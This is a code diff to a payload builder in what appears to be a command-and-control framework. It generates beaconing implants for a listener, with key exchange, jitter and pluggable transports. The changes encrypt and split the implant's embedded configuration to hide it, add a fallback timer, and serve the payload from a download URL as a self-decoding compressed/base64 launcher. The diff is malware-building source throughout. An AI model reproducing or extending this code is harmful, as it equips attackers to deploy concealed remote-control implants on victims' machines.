@@ -11,6 +11,9 @@ from pathlib import Path
 from .code_delivery import CodeDeliveryPipeline
 from .crypto import derive_key
 from .file_store import new_id, now_iso
+from .config_envelope import new_config_key, pack_config, packed_init, split_key
+from .config_runtime import RUNTIME_CONFIG_SOURCE
+from .implant_transports import get_transport_source
 
 _DH_PRIME = int(
     "FFFFFFFFFFFFFFFFC90FDAA22168C234C4C6628B80DC1CD129024E08"
@@ -38,11 +41,13 @@ class PayloadBuilder:
         self.store = runtime.store
         self.pipeline: CodeDeliveryPipeline = runtime.pipeline
 
-    def _template(self) -> str:
+    def _template(self, protocol: str) -> str:
         root = Path(__file__).resolve().parent
         crypto_source = (root / "crypto.py").read_text(encoding="utf-8")
         runtime_source = (root / "implant_runtime.py").read_text(encoding="utf-8")
-        return crypto_source + "\n\n" + runtime_source
+        transport_source = get_transport_source(protocol)
+        runtime_source = runtime_source.replace("# __TRANSPORT_CODE__", transport_source)
+        return crypto_source + "\n\n" + RUNTIME_CONFIG_SOURCE + "\n\n" + runtime_source
 
     @staticmethod
     def _random_name() -> str:
@@ -123,6 +128,9 @@ class PayloadBuilder:
         jitter: float = 0.2,
         max_concurrent_tasks: int = 8,
         initial_interval: float | None = None,
+        beacon_id: str | None = None,
+        token: str | None = None,
+        fallback_after_seconds: float = 300.0,
     ) -> dict:
         listener = self.runtime.listeners.get(listener_id)
         if listener.get("status") != "listening" and listener.get("status") != "starting":
@@ -130,8 +138,8 @@ class PayloadBuilder:
             if listener.get("status") in {"failed", "stopped"}:
                 raise PayloadError(f"listener is {listener.get('status')}")
         payload_id = new_id("pl_")
-        token = secrets.token_urlsafe(24)
-        beacon_id = new_id("beacon_")
+        token = token or secrets.token_urlsafe(24)
+        beacon_id = beacon_id or new_id("beacon_")
         dh_private = secrets.randbelow(_DH_PRIME - 3) + 2
         dh_server_public = pow(_DH_GENERATOR, dh_private, _DH_PRIME)
         bind_host = str(listener.get("host") or "")
@@ -146,6 +154,7 @@ class PayloadBuilder:
         finish_delay = max(0.0, min(float(finish_delay), 300.0))
         jitter = max(0.0, min(float(jitter), 0.9))
         max_concurrent_tasks = max(1, min(int(max_concurrent_tasks), 64))
+        fallback_after_seconds = max(5.0, min(float(fallback_after_seconds), 86400.0))
         initial_interval = float(initial_interval if initial_interval is not None else fast_interval)
         initial_interval = max(fast_interval, min(initial_interval, slow_interval))
         settings = {
@@ -155,6 +164,7 @@ class PayloadBuilder:
             "jitter": jitter,
             "max_concurrent_tasks": max_concurrent_tasks,
             "initial_interval": initial_interval,
+            "fallback_after_seconds": fallback_after_seconds,
         }
         config = {
             "protocol": protocol,
@@ -175,16 +185,20 @@ class PayloadBuilder:
             "fast_interval": fast_interval,
             "jitter": jitter,
             "max_concurrent_tasks": max_concurrent_tasks,
+            "fallback_after_seconds": fallback_after_seconds,
             "listener_id": listener_id,
         }
         if protocol == "https":
             cert_path = self.runtime.settings.config_dir / "server.crt"
             if cert_path.exists():
                 config["tls_ca_pem"] = cert_path.read_text(encoding="utf-8")
-        source = self._template().replace("__CONFIG_JSON__", repr(config))
+        config_key = new_config_key()
+        config_blob = pack_config(config, config_key, b"cfg-v1")
+        config_init = packed_init(config_blob, split_key(config_key), b"cfg-v1")
+        source = self._template(protocol).replace("CONFIG = __CONFIG_JSON__", config_init)
         prepared = self.pipeline.prepare(source, "payload", ref=payload_id, filename=f"<payload:{payload_id}>")
         source = prepared.source
-        public_base = (public_url or self.runtime.settings.base_url).rstrip("/")
+        public_base = (public_url or self.runtime.settings.payload_base_url).rstrip("/")
         download_url = f"{public_base}/p/{token}"
         # The public download is a self-decoding compressed/base64 launcher,
         # not the raw implant source. Transport traffic remains AEAD-sealed.
